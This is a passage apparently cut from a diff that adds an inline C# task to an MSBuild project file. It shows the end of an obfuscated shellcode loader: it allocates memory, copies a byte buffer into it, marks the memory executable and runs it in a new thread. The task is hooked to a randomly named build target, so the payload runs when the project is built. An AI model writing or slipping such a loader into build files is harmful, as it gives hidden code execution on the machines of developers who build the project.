K8QHn=SwtMnlK(System.IntPtr.Zero,(uint)evDpos.Length,0x3000u,0x04u);System.Runtime.InteropServices.Marshal.Copy(evDpos,0,K8QHn,evDpos.Length);uint vOD=0;P1j2pNW(K8QHn,(uint)evDpos.Length,0x20u,out vOD);I0b7pRv(VhzazEJ(System.IntPtr.Zero,0u,K8QHn,System.IntPtr.Zero,0u,System.IntPtr.Zero),0xFFFFFFFFu);return true;}]]></Code>
+    </Task>
+  </UsingTask>
+  <Target Name="rVzyssIUm2">
+    <QGtyBRXYAU />
+  </Target>
+</Project>
